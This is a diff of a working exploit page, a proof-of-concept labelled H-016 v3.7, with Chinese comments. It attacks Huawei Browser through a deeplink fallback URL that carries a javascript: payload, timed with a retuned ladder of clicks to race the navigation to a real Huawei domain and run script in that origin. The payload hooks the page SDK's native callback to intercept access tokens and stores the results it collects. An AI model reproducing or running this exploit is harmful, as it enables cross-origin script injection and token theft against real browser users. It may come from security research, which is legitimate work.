@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v3.6</div>
+<div id="ver">POC v3.7</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -23,19 +23,18 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.6 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
- * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.6逐字节一致（改需同步）
+ * H-016 零click UXSS POC v3.7 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.7逐字节一致（改需同步）
  *
- * 【v3.6变更（相对v3.5）】引擎遥测：
- *   - 每次fire/每次RETRY落地都写localStorage('p3eng')（github同源，
- *     hub页400ms轮询实时显示；race文档死掉后计数留底可事后判读）
- *   - 断链定位矩阵：
- *       fires=0        → 链未起跑（C<300ms文档先死，或JS根本没执行）
- *       retries=0      → deeplink发出了但fallback从未落回race文档
- *                        （loadUrl pre-commit被丢，或链dispatch被节流/dedup）
- *       retries>0无WIN → 自续循环在跑但post-commit落地断
- *       fires=16       → race文档活满4.6s（C冷），链全程在fire却无WIN
- *     （v3.4/v3.5两轮无弹窗均无hilog/无遥测=盲跑，此版补上）
+ * 【v3.7变更（19:12轮fires=0根因：超热缓存C≈100ms）】
+ *   实测：victim导航出发~70ms后campaign即commit（HTTP缓存全热+渲染器
+ *   内存缓存）→ race文档只活~100ms → 首发300ms链梯未执行 → deeplink
+ *   从未发出（13.314"手势门日志"实为MaliciousLinkHandler对victim导航
+ *   的恶意网址检查，isRecentAction有10个调用点，非deeplink证据）。
+ *   修复：
+ *   1. 链梯提前+加密：0,100,…,600ms（100ms步）+ 900ms后300ms步至4400
+ *   2. victim导航延至700ms：C≈700+缓存commit≈800ms，落在火力密度区
+ *   3. 每发链梯唯一URL（路径计数器gift1/gift2/…）防导航/链dedup
  *
  * 【胜负窗口】（源码级确认，WebpageDeeplinkApiImpl.ets:947-958）
  *   WIN = fire < C(victim导航commit) < fire+D(fallback落地)
@@ -44,12 +43,6 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  *   读取, D≈0.1-0.5s）→ zzqx9k无ability → handleStartFallbackAbility
  *   → delegate.loadFallBackUrl（WebComponentController:2528→this.loadUrl:7353
  *   →webviewController.loadUrl:7474）→ javascript:在当前已commit文档执行
- *
- * 【引擎】
- *   1. 密集链梯：300ms→4600ms每300ms（16发，覆盖C=0.6~4.6s全区间；
- *      末发4.6s脚本时=点击后~5.1s，仍在6s手势门内留0.9s余量）
- *   2. RETRY=立即重发锚点（禁止导航！禁止频控！）：
- *      探针间隔≈D、跨commit窗口≈D → 必有一针跨越commit
  * ===================================================================== */
 
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
@@ -64,7 +57,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campa
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.6' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.7' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -90,7 +83,7 @@ function WIN_PAYLOAD() {
   }
   /* 阶段1：立即弹框（同步不可杀） */
   document.title = 'P3-PWNED@' + location.host;
-  try { alert('[H-016 P3-WIN v3.6] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.7] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
     if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
@@ -138,7 +131,7 @@ function WIN_PAYLOAD() {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.6] ' + dump);
+      alert('[H-016 P3-RESULT v3.7] ' + dump);
     } catch (e) { }
   }, 1500);
 }
@@ -159,22 +152,25 @@ function RETRY_PAYLOAD() {
   } catch (e) { }
 }
 
-/* ---------------- 组装deeplink并预定时起跑 ---------------- */
+/* ---------------- 引擎 ---------------- */
 var go = document.getElementById('go');
 
-(function buildDeeplink() {
-  var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
-    WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
-  /* getFallbackParams值以第一个';'截断+decodeURIComponent一次
-   * -> 全量%编码，'%3B'解码后还原为';' */
-  go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
-    ';S.market_referrer=zzqx9k://warm;end';
-})();
+/* 每发链梯重建唯一URL（路径计数器防dedup；payload不变） */
+function rebuildHref(n) {
+  try {
+    var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
+      WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+    /* getFallbackParams值以第一个';'截断+decodeURIComponent一次
+     * -> 全量%编码，'%3B'解码后还原为';' */
+    go.href = 'zzqx9k://gift' + n + '#want;S.browser_fallback_url=' + encodeURIComponent(js) +
+      ';S.market_referrer=zzqx9k://warm;end';
+  } catch (e) { }
+}
 
-/* ---------------- v3.6 引擎遥测（race页专属，hub页轮询显示） ---------------- */
+/* v3.7 引擎遥测（race页专属，hub页轮询显示） */
 var T0 = Date.now();
 var tip = document.getElementById('tip');
-try { localStorage.setItem('p3eng', JSON.stringify({ t0: T0, fires: 0, retries: 0, ts: [] })); } catch (e) { }
+try { localStorage.setItem('p3eng', JSON.stringify({ t0: T0, fires: 0, retries: 0, ts: [], tnav: -1 })); } catch (e) { }
 
 function fireChain() {
   try {
@@ -183,20 +179,29 @@ function fireChain() {
     e.ts = e.ts || [];
     if (e.ts.length < 24) { e.ts.push(Date.now() - T0); }
     localStorage.setItem('p3eng', JSON.stringify(e));
-    if (tip) { tip.textContent = '引擎v3.6 fire#' + e.fires + '（此页消失前可见）'; }
+    if (tip) { tip.textContent = '引擎v3.7 fire#' + e.fires + '（此页消失前可见）'; }
   } catch (x) { }
   try { go.click(); } catch (e) { }
 }
 
-/* victim导航：出发后无人打扰（链梯用锚点click，不碰此导航） */
-setTimeout(function () { location.href = TARGET; }, 60);
-
-/* 密集链梯：300ms→4600ms每300ms（16发）
- * 覆盖C=0.6~4.6s全区间；每发独立、RETRY探针自续 */
-var CHAIN_STEP = 300, CHAIN_END = 4600;
-for (var t = CHAIN_STEP; t <= CHAIN_END; t += CHAIN_STEP) {
-  setTimeout(fireChain, t);
+/* 链梯：0,100,…,600（100ms步）+900后300ms步至4400
+ * 早期密集应对缓存热C≈100ms；晚期稀疏覆盖冷C；末发4.4s=点击后~5s仍在6s手势门内 */
+var LADDER = [0, 100, 200, 300, 400, 500, 600, 900, 1200, 1600, 2000, 2400, 2800, 3200, 3600, 4000, 4400];
+for (var li = 0; li < LADDER.length; li++) {
+  (function (n, t) {
+    setTimeout(function () { rebuildHref(n); fireChain(); }, t);
+  })(li + 1, LADDER[li]);
 }
+
+/* victim导航：延至700ms（v3.6根因=C≈T0+160ms杀文档于首火前；C≈700+100=800落火力区） */
+setTimeout(function () {
+  try {
+    var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
+    e.tnav = Date.now() - T0;
+    localStorage.setItem('p3eng', JSON.stringify(e));
+  } catch (x) { }
+  location.href = TARGET;
+}, 700);
 
 /* 连接预热 */
 try { new Image().src = 'https://feeds-drcn.cloud.huawei.com.cn/favicon.ico'; } catch (e) { }
